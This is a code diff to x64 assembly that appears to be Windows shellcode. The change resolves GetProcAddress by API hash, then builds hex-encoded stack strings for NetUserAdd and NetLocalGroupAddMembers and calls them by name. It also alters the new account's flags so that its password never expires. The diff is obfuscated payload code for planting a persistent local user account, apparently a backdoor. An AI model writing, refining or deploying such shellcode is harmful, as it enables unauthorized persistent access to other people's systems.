@@ -37,6 +37,11 @@ search_kernel32:
     call lookup_api
     mov [rbp - 8], rax
 
+    mov rcx, r12
+    mov r8d, 0x7c0dfcaa
+    call lookup_api
+    mov [rbp - 72], rax
+
 load_netapi32:
     mov rax, 0x323369706174656e
     mov [rbp - 512], rax
@@ -54,14 +59,30 @@ load_netapi32:
 
     mov r13, rax
 
-    mov rcx, r13
-    mov r8d, 0xcd7cdf5e
-    call lookup_api
-    mov [rbp - 16], rax
+    mov rax, 0x417265735574654e
+    mov [rbp - 512], rax
+    mov word ptr [rbp - 504], 0x6464
+    mov byte ptr [rbp - 502], 0
 
     mov rcx, r13
-    mov r8d, 0xc30c3dd7
-    call lookup_api
+    lea rdx, [rbp - 512]
+    sub rsp, 32
+    call [rbp - 72]
+    add rsp, 32
+    mov [rbp - 16], rax
+
+    mov rax, 0x6c61636f4c74654e
+    mov [rbp - 512], rax
+    mov rax, 0x64644170756f7247
+    mov [rbp - 504], rax
+    mov rax, 0x00737265626d654d
+    mov [rbp - 496], rax
+
+    mov rcx, r13
+    lea rdx, [rbp - 512]
+    sub rsp, 32
+    call [rbp - 72]
+    add rsp, 32
     mov [rbp - 24], rax
 
 load_advapi32:
@@ -132,7 +153,7 @@ build_user_info_1:
     mov dword ptr [rbp - 156], 1
     mov qword ptr [rbp - 152], 0
     mov qword ptr [rbp - 144], 0
-    mov dword ptr [rbp - 136], 0x0201
+    mov dword ptr [rbp - 136], 0x10201
     mov dword ptr [rbp - 132], 0
     mov qword ptr [rbp - 128], 0
 
